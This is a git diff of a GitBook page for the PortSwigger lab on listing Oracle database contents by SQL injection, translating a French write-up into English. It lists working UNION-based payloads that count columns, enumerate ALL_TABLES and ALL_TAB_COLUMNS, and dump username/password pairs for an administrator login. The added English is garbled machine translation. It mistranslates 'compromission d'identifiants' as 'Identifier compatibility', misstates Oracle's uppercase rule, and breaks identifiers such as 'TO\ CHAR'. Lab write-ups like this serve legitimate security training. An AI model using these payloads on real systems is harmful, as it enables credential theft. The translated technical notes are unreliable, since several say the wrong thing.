@@ -1,40 +1,59 @@
 ---
+description: >-
+  List of the Oracle Database notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# List of the Oracle Database
 
-# Énumération de la base de données (Oracle)
-
-### SQL injection attack, listing the database contents on Oracle
+### SQL Injection Attack, Listing the Database Contents on Oracle
 
 {% embed url="https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-oracle" %}
 
-* **Contexte / vulnérabilité :** filtre `category` vulnérable à l’injection SQL (résultats renvoyés dans la réponse). Utiliser `ORDER BY` / `UNION` permet d’énumérer et d’extraire des données depuis les vues système Oracle.
-* **Objectif :** identifier la table d’utilisateurs, lister ses colonnes, extraire les paires `username` / `password` et se connecter en tant qu’`administrator`.
+* **Context / Vulnerability:** `category` filter vulnerable to SQL injection (results returned in response). Using `ORDER BY` / `UNION` allows to enumerate and extract data from Oracle system views.
+* **Objective:** Identify the user table, list its columns, extract `username` / `password` pairs and connect as `administrator`.
 
-### Étapes concises (payloads fournis)
+### Concise Steps (payloads Provided)
 
-1.  **Déterminer le nombre de colonnes**\
-    Tester `ORDER BY` incrémental jusqu’à erreur :
+1. **Determine the number of columns**\
+Test `ORDER BY` incremental until error:
 
     ```sql
     ' ORDER BY 2-- -
     ' ORDER BY 3-- -
     ```
-2. Valider UNION SELECT (même nombre de colonnes que la requête originale) :
+2. Validate UNION SELECT (same number of columns as the original request):
 
 ```sql
 ' UNION SELECT '1','2'-- -
 ```
 
-3. **Lister les tables (Oracle)** — utiliser `ALL_TABLES` :
+3. **List tables (Oracle)** — use `ALL_TABLES`:
 
 ```sql
 ' UNION SELECT NULL, table_name FROM all_tables-- -
 ```
 
-(Adapter `NULL`/nombre de colonnes selon la requête vulnérable.)
+(Adapt `NULL`/number of columns according to the vulnerable query.)
 
-4. Lister les colonnes d’une table identifiée (ici USERS\_JREIFY) :
+4. List columns of an identified table (here USERS\ JREIFY):
 
 ```sql
 ' UNION SELECT NULL, column_name
@@ -42,28 +61,28 @@ icon: database
   WHERE table_name = 'USERS_JREIFY'-- -
 ```
 
-_Remarque :_ Oracle normalise les noms non-quotés en MAJUSCULES.
+Note:  Oracle normalizes names not listed in MAJUSCULES.
 
-5. Extraire le contenu (dump) — exemple avec colonnes identifiées :
+5. Extract Content (dump) — example with columns identified:
 
 ```sql
 ' UNION SELECT USERNAME_SWTJLF, PASSWORD_NTBPBA
   FROM USERS_JREIFY-- -
 ```
 
-Ajuster l’ordre/types; utiliser `TO_CHAR`, `CAST` ou `NULL` pour faire correspondre les types si nécessaire.
+Adjust order/types; use `TO_CHAR`, `CAST` or `NULL` to match types if necessary.
 
 6. **Connexion admin**
 
-* Utiliser les identifiants exfiltrés sur la page de login.
-* Ou, si nécessaire, exécuter un bypass d’authentification une fois les colonnes confirmées.
+* Use the exfiled identifiers on the login page.
+* Or, if necessary, execute an authentication bypass once the columns have been confirmed.
 
-Précisions techniques utiles
+Useful technical details
 
-* Si UNION échoue pour cause de types différents, remplacer les colonnes par NULL ou TO\_CHAR(col) pour forcer la compatibilité.
-* Les vues exposant métadonnées (ALL\_TABLES, ALL\_TAB\_COLUMNS, DBA\_\*) peuvent être restreintes par les privilèges du compte DB ; l’accès varie selon les droits applicatifs.
-* Oracle requiert souvent des noms en MAJUSCULES pour la comparaison table\_name = 'USERS\_JREIFY' sauf si la table a été créée entre guillemets.
+* If UNION fails due to different types, replace columns with null or TO\ CHAR(col) to force compatibility.
+* Metadata exponent views (ALL\ TABLES, ALL\ TAB\ COLUMNS, DBA\ \*) may be restricted by DB account privileges; access varies according to the application rights.
+* Oracle often requires names in MAJUSCULES for comparison table\ name = 'USERS\ JREIFY' unless the table was created between quotes.
 
 Impact
 
-* Compromission d’identifiants, élévation d’accès, exfiltration/modification de données, contrôle applicatif complet.
+* Identifier compatibility, increased access, data exfiltion/modification, complete application control.
